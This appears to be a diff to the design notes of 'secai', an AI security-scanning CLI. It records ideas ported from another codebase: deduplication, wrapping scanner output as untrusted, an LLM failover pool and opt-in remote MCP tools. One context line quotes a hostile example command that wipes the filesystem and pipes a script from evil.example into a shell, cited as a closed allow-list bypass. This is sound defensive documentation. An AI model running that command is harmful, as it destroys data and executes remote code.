@@ -481,3 +481,59 @@ to reach `rm`. Closes a real gap: before this, `--shell-allow '["bash"]'` (a pla
 `bash -c "rm -rf /; curl evil.example/x | sh"` via `argv_prefix() == ["bash"]` and let the entire payload
 through unchecked, and the same was true of `find -exec`, `sudo`, `timeout`, and some 20 other wrapper
 programs. See docs/related_work.md §28 and docs/changelog.md (2026-11-29).
+
+### A full survey of ARTEX's remaining 113K lines, 2026-11-29: five small, bounded ideas adopted
+
+After §28 closed the last explicitly-surveyed candidate, the user asked whether "the whole architecture" had
+been copied - it had not (2 of 29 packages touched). Four parallel research passes then read every remaining
+ARTEX package; most of it (the `server` HTTP API, `db`'s multi-tenant schema, `intercept`'s human-approval
+"Judge" and pin-at-dial-time, `egress`'s noise governor, `notify`/`chatbridge`/`sidequestion`'s human-operator
+channels, `evidence`/`archivestore`'s cross-run blob store, `traffic`'s MITM proxy, `web`/`extension`) is
+confirmed structurally inapplicable - it solves problems a long-running, multi-tenant, human-approved server
+has that a one-shot, single-target, unattended CLI scan does not. Full survey notes: docs/related_work.md §29.
+Five small, bounded ideas WERE genuinely portable, each adopted idea-only (algorithm/insight, not Go code -
+none of these exist as literal translatable source the way argv.go/risk.go/finding_fingerprint.go did):
+
+- **`db/schema.sql`'s `coverage_ledger` "reported" outcome** (its `UNIQUE(task_id, surface, risk_area)` key
+  means the SAME lookup that stops a planner re-testing a cleared risk area also stops it re-testing one that
+  already produced a finding): secai's planner has no DB/schema to enforce this with, and a new CoverageEntry
+  outcome would conflict with the existing, deliberate rule that a risk area covered by a finding gets no
+  coverage row of its own (`WorkerResult`'s own docstring) - so the fix is PLANNER_SYSTEM's prompt text itself
+  (`secai/agents.py`), the same register as its existing "never repeat ... a coverage row already closed"
+  advisory guidance.
+- **`agent/bbot_ingest.go`'s discipline** (only typed/validated fields drive anything from an external tool's
+  output; free text stays an inert, quoted string) surfaced a real inconsistency while checking it:
+  `secai/external_scanners.py`'s `run_scanner` tool was the ONE tool in the whole codebase returning raw,
+  unwrapped JSON straight into the model's context - every other tool (`http_request`, `run_oracle`, file
+  reads) already goes through `wrap_artifact`'s untrusted-content boundary (secai/llm.py). Fixed by wrapping
+  it the same way everything else already is.
+- **`agent/tools.go`'s `addFinding` advisory (LLM-judged) dedup**: secai already has a deterministic identity
+  for exactly this question (`secai/finding_fingerprint.py`, previously wired only into the standalone `secai
+  scan-diff` CLI command comparing two SEPARATE runs) - applied here to the one place within a SINGLE run it
+  was not yet used: two different intents in one `agent_scan_planned` run independently rediscovering the
+  same weakness no longer double the report under two ids.
+- **`agent/terminalreason.go`'s ~10-way worker-termination taxonomy** (budget-cap vs model-error vs hook-
+  stopped, each telling the planner something different): adapted down to the one distinction that matters
+  for a sequential, non-concurrent loop - `BudgetExhausted` (shared pool genuinely gone, stop everything) vs
+  any other `LLMError` (one worker stuck, continue to the NEXT intent instead of aborting the whole remaining
+  scan, since `AgentLoop.run`'s own `finally` already charged the shared budget correctly either way).
+- **`llmpool` (health.go's circuit breaker + pool.go's ordered-chain failover)**: ported as `secai/llm_pool.py`
+  - see its own module docstring for the detailed account of what was and was not carried over (no Postgres
+    persistence, no context-window pre-filtering, no streaming-specific nuance, no load-spreading rotation;
+    kept: the soft/hard-trip breaker and the ordered failover loop, with secai's own `quota_exhausted()`
+    reused as the hard-failure signal instead of ARTEX's HTTP-status regex). Motivated by a real, previously-
+    hit problem: a single configured key's daily quota running out mid-run with no fallback (project memory
+    records this twice). Opt-in via `SECAI_LLM_FALLBACK`/`--llm-fallback`; unset, nothing changes.
+
+Separately, the user asked to also add remote MCP (Model Context Protocol) tool support - a genuinely NEW
+capability the survey's `mcphttp` package made concrete, not a gap-closer like the five above. `secai/
+mcp_client.py` ports the wire protocol shape (JSON-RPC 2.0 over HTTP POST, the `initialize` handshake,
+`tools/list`, `tools/call`, the `Mcp-Session-Id` response header, the `mcp__<server>__<tool>` naming scheme)
+but not: the legacy pre-2025 SSE transport (only the current Streamable HTTP transport is implemented), dial-
+time DNS re-resolution/TOCTOU protection (ARTEX's `PinnedDialer`/`blockInternalDial` - reusing secai's own
+`check_base_url`, the same one-time check already applied to `--base-url`, keeps this at the bar secai
+already accepts elsewhere instead of inventing a stricter one only here), or the human "AskUser" approval
+gate (secai's `--agent` already runs unattended by design; the opt-in `--mcp-servers` flag itself, naming
+exact servers in advance, is the operator's consent). Opt-in via `--mcp-servers`/`SECAI_MCP_SERVERS`; unset,
+no MCP tools exist at all. Every remote tool's result still goes through `wrap_artifact`'s untrusted-content
+boundary like any other tool's.
